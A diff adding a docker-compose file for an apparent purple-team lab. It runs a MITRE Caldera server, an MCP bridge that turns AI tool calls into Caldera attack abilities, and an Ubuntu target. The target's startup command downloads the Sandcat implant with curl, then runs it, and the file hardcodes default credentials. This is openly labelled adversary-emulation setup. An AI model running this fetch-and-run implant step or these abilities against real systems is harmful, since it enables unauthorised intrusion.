@@ -1,0 +1,75 @@
+# auspex × Caldera + MCP purple-team prototype
+#
+# Brings up a self-contained Caldera v5 server, an MCP bridge container,
+# and a Linux target running Sandcat (Caldera's default implant). The
+# auspex-control plane is expected to be reachable on the host network
+# at AUSPEX_CONTROL_URL (default http://host.docker.internal:9090).
+#
+# Usage:
+#   docker compose up -d        # bring up Caldera + MCP + target
+#   docker compose logs -f caldera
+#   docker compose down -v      # tear down + volumes
+#
+# Note: Caldera ships a default red:red / blue:blue admin credential
+# for v5. CHANGE BEFORE EXPOSING ON ANY SHARED NETWORK. This prototype
+# binds 8888 only to 127.0.0.1.
+
+version: "3.8"
+
+services:
+  caldera:
+    # Pin to mitre/caldera 5.1 (tag may differ in your registry; check
+    # github.com/mitre/caldera/releases for the latest stable).
+    image: mitre/caldera:5.1
+    container_name: auspex-caldera
+    ports:
+      - "127.0.0.1:8888:8888"   # Caldera UI + REST API
+      - "127.0.0.1:8443:8443"   # Caldera HTTPS
+    environment:
+      # Built-in admin user; change for any prod use.
+      - CALDERA_USERNAME=red
+      - CALDERA_PASSWORD=red
+    volumes:
+      - caldera-data:/opt/caldera/data
+      - ./caldera-conf:/opt/caldera/conf:ro
+    networks:
+      - caldera-net
+
+  caldera-mcp-bridge:
+    # The auspex-caldera-bridge daemon, built from cmd/auspex-caldera-bridge.
+    # Subscribes to auspex control plane SSE on the host network, translates
+    # tool calls into Caldera ability dispatches.
+    build:
+      context: ../..
+      dockerfile: prototypes/auspex-caldera-mcp/Dockerfile.bridge
+    container_name: auspex-caldera-bridge
+    environment:
+      - CALDERA_URL=http://caldera:8888
+      - CALDERA_API_KEY=red-api-key
+      - AUSPEX_CONTROL_URL=http://host.docker.internal:9090
+      - AUSPEX_BENCH_TOKEN=${AUSPEX_BENCH_TOKEN:-}
+    depends_on:
+      - caldera
+    networks:
+      - caldera-net
+    extra_hosts:
+      - "host.docker.internal:host-gateway"
+
+  target-linux:
+    # Demo target: Ubuntu 22.04 with the Sandcat implant pre-deployed
+    # via init script. Real customer engagements would point at the
+    # actual target, not this synthetic.
+    image: ubuntu:22.04
+    container_name: auspex-caldera-target
+    command: ["/bin/bash", "-c", "apt-get update && apt-get install -y curl && curl -sk -X POST -H 'file:sandcat.go' -H 'platform:linux' http://caldera:8888/file/download > /tmp/sandcat && chmod +x /tmp/sandcat && /tmp/sandcat -server http://caldera:8888 -group red -v && tail -f /dev/null"]
+    depends_on:
+      - caldera
+    networks:
+      - caldera-net
+
+volumes:
+  caldera-data:
+
+networks:
+  caldera-net:
+    driver: bridge
